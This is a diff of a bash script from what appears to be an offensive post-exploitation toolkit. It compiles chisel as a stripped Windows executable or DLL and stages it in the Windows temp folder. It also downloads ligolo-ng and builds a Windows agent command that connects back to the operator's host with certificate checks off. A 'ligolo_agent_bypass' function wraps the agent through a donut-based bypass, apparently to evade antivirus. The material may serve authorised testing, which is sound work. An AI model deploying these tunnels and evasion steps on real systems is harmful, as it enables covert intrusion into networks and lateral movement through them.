@@ -9,7 +9,7 @@ get_chisel() {
         chisel_file="windows_amd64"        
     fi
     if [[ -z $chisel_version ]]; then
-        chisel_version="1.10.1"
+        chisel_version="1.12.0"
     fi
     local chisel_url="https://github.com/jpillora/chisel/releases/expanded_assets/v$chisel_version"
     local chisel_assets=$(curl -s $chisel_url | grep -oP 'href="\K[^"]+')    
@@ -27,40 +27,84 @@ get_chisel() {
     done <<< "$chisel_assets"
 }
 
+download_chisel() {
+    compile_chisel "$1" "$2"
+}
+
 compile_chisel() {
     local go_version=$1
     if [[ -z "$go_version" ]]; then
-        go_version="1.19" 
+        go_version="1.27" 
     fi
     local chisel_version=$2
     if [[ -z "$chisel_version" ]]; then
-        chisel_version="1.10.1"
+        chisel_version="1.12.0"
     fi
-    local chisel_file="chisel"
-    local main_file="main"
-    if [[ ! -z "$chisel_windows" ]] && [[ "$chisel_windows" == "true" ]] ; then
+    echo "Compiling chisel with Go version: $go_version and Chisel version: $chisel_version"
+    chisel_file="chisel"
+    local chisel_additional_options="-o $chisel_file ." 
+    local go_build="go build"
+    echo "chisel_windows: $chisel_windows"
+    if [[ ! -z "$chisel_windows" && "$chisel_windows" == "true" ]]  || [[ ! -z "$chisel_type" && "$chisel_type" == "windows" ]]; then
+        echo "Building chisel for Windows..."
         env_options="-e GOOS=windows -e GOARCH=amd64"
-        main_file="main.exe"
         chisel_file="chisel.exe"
+        chisel_additional_options="-ldflags=\"-s -w\" -o $chisel_file ."
     fi
-    #overwrite chisel file name if provided
-    if [[ ! -z $chisel_filename ]]; then
-        chisel_file=$chisel_filename
+    if [[ -z $golang_image ]]; then
+        golang_image="golang"
     fi
+    local chisel_subfolder=""
+    if [[ ! -z "$chisel_type" ]] && [[ "$chisel_type" == "dll" ]] ; then
+        set_chisel_winlib_go
+        env_options="-e GOOS=windows -e GOARCH=amd64 -e CGO_ENABLED=1"
+        chisel_file=chisel.dll
+        chisel_subfolder="winlib/"
+        chisel_additional_options="-buildmode=c-shared -o $chisel_file ./winlib"
+        golang_image=ghcr.io/x1unix/docker-go-mingw/go-mingw
+        main_go_file="chisel-$chisel_version/main.go"
+        backup_go_file="chisel-$chisel_version/main.go.bak"
+        go_build="go mod tidy && go build"
+    fi  
+    echo "Chisel file: $chisel_file"
     if [[ -f "$chisel_file" ]]; then
         echo "Chisel binary already exists, skipping compilation."
         return 1
     fi
     local chisel_src="https://github.com/jpillora/chisel/archive/refs/tags/v$chisel_version.tar.gz"
-    if [[ ! -f "chisel.tar.gz" ]]; then
-        wget -q $chisel_src -O chisel.tar.gz
-        tar xvf chisel.tar.gz
-        sed -i 's/0\.0\.0-src/'$chisel_version'/g' chisel-$chisel_version/share/version.go
+    local chisel_tar="chisel-$chisel_version.tar.gz"
+    if [[ ! -f "$chisel_tar" ]]; then
+        wget -q $chisel_src -O $chisel_tar
     fi
-    docker run -it --rm -v $(pwd)/chisel-$chisel_version:/opt/chisel -w /opt/chisel $env_options golang:$go_version go build main.go
-    cp chisel-$chisel_version/$main_file $chisel_file
+    if [[ ! -f "chisel-$chisel_version/main.go" ]]; then
+        echo "Chisel main.go not found, extracting from tar..."
+        tar xvf $chisel_tar
+        sed -i 's/0\.0\.0-src/'$chisel_version'/g' chisel-$chisel_version/share/version.go 
+    fi
+    if [[ ! -z "$chisel_type" ]] && [[ "$chisel_type" == "dll" ]] ; then
+        if [[ ! -f "$backup_go_file" ]]; then
+            mv "$main_go_file" "$backup_go_file"
+        fi
+        temp_go_file="chisel-$chisel_version/temp.go"
+        cp "$backup_go_file" "$main_go_file"
+    fi
+    local docker_cmd="docker run -it --rm  -v $(pwd)/chisel-$chisel_version:/opt/chisel -w /opt/chisel $env_options $golang_image:$go_version bash -c \"$go_build $chisel_additional_options\""
+    echo "$docker_cmd"
+    eval $docker_cmd
+    cp chisel-$chisel_version/${chisel_file} $chisel_file
 }
 
+set_chisel_winlib_go() {
+
+    if [[ ! -d "chisel-$chisel_version" ]]; then
+        echo "Chisel source directory not found, creating it..."
+    fi
+    if [[ ! -d "chisel-$chisel_version/winlib" ]]; then
+        mkdir -p "chisel-$chisel_version/winlib"
+    fi        
+    cp $SCRIPTDIR/../go/winlib.go "chisel-$chisel_version/winlib/winlib.go"
+
+}
 start_chisel_server() {
     if [ ! -f "chisel" ]; then
         echo "Chisel binary not found. Please compile or download it first."
@@ -147,8 +191,9 @@ get_chisel_client_commands() {
         chisel_client_options+=" "
     fi
     local chisel_file="chisel"
+    set_windows_temp_dir
     if [[ -z $chisel_windows_folder_path ]]; then
-        chisel_windows_folder_path='C:\Windows\Temp\'
+        chisel_windows_folder_path="$temp_dir\\"
     fi
     if [[ ! -z "$chisel_windows" ]] && [[ "$chisel_windows" == "true" ]] ; then
         chisel_file=$chisel_windows_folder_path'chisel.exe'
@@ -238,6 +283,7 @@ get_chisel_client_commands() {
     local final_command="$chisel_file client $chisel_server_ip:$chisel_server_port $chisel_client_options"
     echo "$final_command" >> $log_dir/chisel.log
     echo "$final_command"
+    client_chisel_command="$final_command"
 }
 
 wait_for_chisel_client_connect() {
@@ -377,10 +423,11 @@ run_chisel_command_psexec() {
 }
 
 compile_and_start_chisel_server() {
-
+    echo "Compiling and starting chisel server..."
     compile_chisel >> $log_dir/chisel.log 2>&1
     if [[ -z $chisel_windows ]]; then
         chisel_windows=true
+        echo "Chisel Windows build is enabled."
     fi
     compile_chisel >> $log_dir/chisel.log 2>&1
     start_chisel_server >> $log_dir/chisel.log 2>&1
@@ -505,4 +552,81 @@ configure_shell_for_chisel() {
         eval $chisel_client_command >> $log_dir/chisel.log 2>&1
     fi
     host_ip=$chisel_local_interface
+}
+
+
+run_ligolo() {
+    download_ligolo
+    echo "Running Ligolo setup."
+    if ip -d link show dev ligolo | grep $USER; then
+        echo "Ligolo interface already exists."
+    else
+        echo "Creating Ligolo interface."
+        sudo /usr/bin/ip tuntap add user $USER mode tun ligolo
+        sudo /usr/bin/ip link set ligolo up
+    fi
+    if pgrep -f "/tmp/proxy -selfcert" > /dev/null; then
+        echo "Ligolo proxy is already running."
+    else
+        cp ./proxy /tmp/proxy
+        sudo /tmp/proxy -selfcert
+    fi
+}
+
+ligolo_add_route() {
+    if [[ -z "$1" ]]; then
+        echo "No route specified for ligolo."
+        return 1
+    fi
+    echo "Adding route $1 to Ligolo interface"
+    if sudo /usr/bin/ip route show | grep -q "$1"; then
+        echo "Route $1 already exists."
+    else
+        sudo /usr/bin/ip route add "$1" dev ligolo
+    fi
+}
+
+download_ligolo() {
+    echo "Downloading Ligolo components."
+    local ligolo_version="0.9.2"
+    local ligolo_proxy="https://github.com/nicocha30/ligolo-ng/releases/download/v$ligolo_version/ligolo-ng_proxy_${ligolo_version}_linux_amd64.tar.gz"
+    local ligolo_agent="https://github.com/nicocha30/ligolo-ng/releases/download/v$ligolo_version/ligolo-ng_agent_${ligolo_version}_linux_amd64.tar.gz"
+    local ligolo_windows_agent="https://github.com/nicocha30/ligolo-ng/releases/download/v$ligolo_version/ligolo-ng_agent_${ligolo_version}_windows_amd64.zip"
+    if [[ ! -f "proxy" ]]; then
+        wget -O ligolo-ng_proxy.tar.gz "$ligolo_proxy"
+        tar -xzf ligolo-ng_proxy.tar.gz
+    fi
+    if [[ ! -f "ligolo-ng_agent.tar.gz" ]]; then
+        wget -O ligolo-ng_agent.tar.gz "$ligolo_agent"
+        tar -xzf ligolo-ng_agent.tar.gz
+    fi
+    if [[ ! -f "ligolo-ng_agent_windows.zip" ]]; then
+        wget -O ligolo-ng_agent_windows.zip "$ligolo_windows_agent"
+        unzip -o ligolo-ng_agent_windows.zip
+    fi
+
+}
+
+get_ligolo_agent_commands() {
+    set_windows_temp_dir
+    local ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
+    echo "Ligolo proxy is running on port $ligolo_proxy_port"
+    local command="$temp_dir\\agent.exe --connect $host_ip:$ligolo_proxy_port --ignore-cert"
+    generate_windows_download "agent.exe" "$temp_dir\\agent.exe"
+    echo "$command"
+    agent_command="$command"
+}
+
+get_ligolo_proxy_commands() {
+    echo 'session'
+    echo 'tunnel_start'
+}
+
+ligolo_agent_bypass() {
+    local target_binary="agent.exe"
+    local agent_command
+    get_ligolo_agent_commands
+    agent_command=$(echo "$agent_command" | sed -E 's/.*\\agent.exe//')
+    local target_binary_arguments="$agent_command"
+    create_donut_bypass
 }
